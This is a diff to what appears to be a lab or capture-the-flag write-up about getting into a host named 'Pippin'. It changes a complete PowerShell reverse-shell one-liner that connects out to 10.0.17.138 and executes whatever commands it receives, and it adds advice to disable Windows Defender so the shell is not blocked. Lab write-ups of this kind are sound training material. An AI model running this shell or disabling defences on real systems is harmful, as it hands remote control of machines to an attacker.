@@ -42,5 +42,7 @@ From here, we have another way into Pippin.
 ## Windows Powershell Reverse Shell
 We were given this code, which creates a NetCat server on Powershell:
 ```
-powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.138',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.138','4449'); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
+
+Windows Defender will block this by default, so we need to disable it by going to **Windows Security**.
